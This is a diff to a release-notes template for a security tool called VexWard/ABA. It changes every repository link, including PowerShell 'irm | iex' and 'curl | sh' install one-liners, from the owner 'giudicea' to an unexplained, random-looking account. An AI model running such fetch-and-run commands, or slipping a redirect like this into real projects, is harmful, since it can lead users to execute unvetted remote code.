@@ -119,7 +119,7 @@ release:
 
     > **This is a beta.** It goes to PCs that chose to get new versions early (Settings → Updates in the app,
     > or `aba update channel beta`), a few days before the release. It's signed and checked exactly like a release.
-    > For everyone else: the latest release is at [releases/latest](https://github.com/giudicea/VexWard/releases/latest).
+    > For everyone else: the latest release is at [releases/latest](https://github.com/4inzOoalGown/VexWard/releases/latest).
     {{- end }}
 
     > It's not an antivirus. It's a better one.
@@ -130,7 +130,7 @@ release:
     **Windows 10/11** (x64 and ARM): download `ABA-Setup.exe` below, double-click it and follow the steps.
     Or in PowerShell (downloads this release, checks its signature and hash, runs the guided setup):
     ```powershell
-    irm https://raw.githubusercontent.com/giudicea/VexWard/main/install.ps1 | iex
+    irm https://raw.githubusercontent.com/4inzOoalGown/VexWard/main/install.ps1 | iex
     ```
 
     **macOS 14 or newer** (early; Apple silicon and Intel): download `ABA-macOS.pkg` below. It isn't
@@ -140,15 +140,15 @@ release:
 
     **Linux** (early; needs systemd): checks the release's signature, then runs the setup:
     ```sh
-    curl -fsSL https://raw.githubusercontent.com/giudicea/VexWard/main/install.sh | sh
+    curl -fsSL https://raw.githubusercontent.com/4inzOoalGown/VexWard/main/install.sh | sh
     ```
     or use the `.deb`, `.rpm` or tarball below.
 
     Then try it safely with `aba test`. {{ if .Prerelease }}On the beta channel with automatic updates on? You'll get
     this version within a day, or run `aba update` now.{{ else }}Already installed with automatic updates on? You'll get
-    this version within a day, or run `aba update` now.{{ end }} What's new: [CHANGELOG.md](https://github.com/giudicea/VexWard/blob/main/CHANGELOG.md).
+    this version within a day, or run `aba update` now.{{ end }} What's new: [CHANGELOG.md](https://github.com/4inzOoalGown/VexWard/blob/main/CHANGELOG.md).
 
-    [Watch it catch a real Discord token stealer (47 s video)](https://github.com/giudicea/VexWard/blob/main/docs/demo.mp4)
+    [Watch it catch a real Discord token stealer (47 s video)](https://github.com/4inzOoalGown/VexWard/blob/main/docs/demo.mp4)
   footer: |
     **Verify a manual download** before running it:
     ```powershell
